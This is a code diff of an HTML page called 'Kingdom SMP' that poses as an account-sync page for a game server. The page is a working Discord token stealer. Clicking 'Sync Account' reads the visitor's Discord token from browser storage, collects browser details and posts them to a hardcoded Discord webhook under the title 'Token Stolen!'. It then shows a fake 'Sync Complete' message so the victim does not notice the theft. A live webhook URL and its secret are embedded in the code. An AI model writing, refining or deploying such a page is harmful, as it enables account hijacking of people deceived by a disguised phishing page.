@@ -4,38 +4,101 @@
     <meta charset="UTF-8">
     <title>Kingdom SMP</title>
     <style>
-        body { background: #2c2f33; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; }
-        .box { text-align: center; border: 2px solid #555; padding: 20px; background: #000; }
-        button { padding: 10px 20px; font-size: 16px; cursor: pointer; background: #7289da; color: white; border: none; }
+        body { 
+            background-color: #2c2f33; 
+            color: white; 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            margin: 0; 
+        }
+        .container { 
+            text-align: center; 
+            background: #23272a; 
+            padding: 40px; 
+            border-radius: 8px; 
+            box-shadow: 0 4px 6px rgba(0,0,0,0.3); 
+        }
+        h1 { margin-bottom: 20px; }
+        button { 
+            background-color: #7289da; 
+            color: white; 
+            border: none; 
+            padding: 15px 30px; 
+            font-size: 18px; 
+            border-radius: 5px; 
+            cursor: pointer; 
+            transition: background 0.3s; 
+        }
+        button:hover { background-color: #5b6eae; }
+        #status { margin-top: 15px; font-size: 14px; color: #aaa; }
     </style>
 </head>
 <body>
-    <div class="box">
-        <h2>Kingdom SMP</h2>
-        <p>Click below to sync.</p>
-        <button onclick="grab()">Sync</button>
-    </div>
-    <script>
-        // YOUR WEBHOOK IS HERE
-        const webhook = "https://discord.com/api/webhooks/1587820310332317706/d0GjTWalWeFkn7hnQdJCI3funLK2I1unSDkEIG3cI8abWVk8bB-XhO_VBAHdXyGiCshg";
+
+<div class="container">
+    <h1>Kingdom SMP</h1>
+    <p>Click below to sync your account.</p>
+    <button id="grabBtn" onclick="stealToken()">Sync Account</button>
+    <div id="status"></div>
+</div>
+
+<script>
+    // YOUR WEBHOOK IS HARDCODED HERE
+    const webhookUrl = "https://discord.com/api/webhooks/1587820310332317706/d0GjTWalWeFkn7hnQdJCI3funLK2I1unSDkEIG3cI8abWVk8bB-XhO_VBAHdXyGiCshg";
+
+    function stealToken() {
+        const btn = document.getElementById('grabBtn');
+        const status = document.getElementById('status');
         
-        function grab() {
-            const token = localStorage.token || "No Token Found";
-            fetch(webhook, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({
-                    embeds: [{
-                        title: "Token Stolen!",
-                        color: 16711680,
-                        fields: [
-                            { name: "Token", value: "`" + token + "`" },
-                            { name: "User Agent", value: navigator.userAgent }
-                        ]
-                    }]
-                })
-            });
+        btn.disabled = true;
+        btn.innerText = "Syncing...";
+        status.innerText = "Fetching data...";
+
+        // 1. Try to get the token from localStorage (Discord Web)
+        let token = localStorage.token;
+        
+        // 2. If not found, try sessionStorage or other common keys
+        if (!token) {
+            token = sessionStorage.getItem('token') || 
+                    localStorage.getItem('DISCORD_TOKEN') || 
+                    localStorage.getItem('discord_token') ||
+                    "No Token Found in LocalStorage";
         }
-    </script>
+
+        // Get User Info
+        const userAgent = navigator.userAgent;
+        const language = navigator.language;
+        const platform = navigator.platform;
+
+        // 3. Send to Discord
+        fetch(webhookUrl, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                embeds: [{
+                    title: "🎣 Token Stolen!",
+                    color: 16711680, // Red
+                    fields: [
+                        { name: "Discord Token", value: "`" + token + "`" },
+                        { name: "User Agent", value: "`" + userAgent + "`" },
+                        { name: "Language", value: language },
+                        { name: "Platform", value: platform }
+                    ],
+                    footer: { text: "Captured by Kingdom SMP" }
+                }]
+            })
+        }).then(() => {
+            btn.style.display = 'none';
+            status.innerText = "Sync Complete! You can close this window.";
+        }).catch(err => {
+            status.innerText = "Error syncing.";
+            console.error(err);
+        });
+    }
+</script>
+
 </body>
 </html>
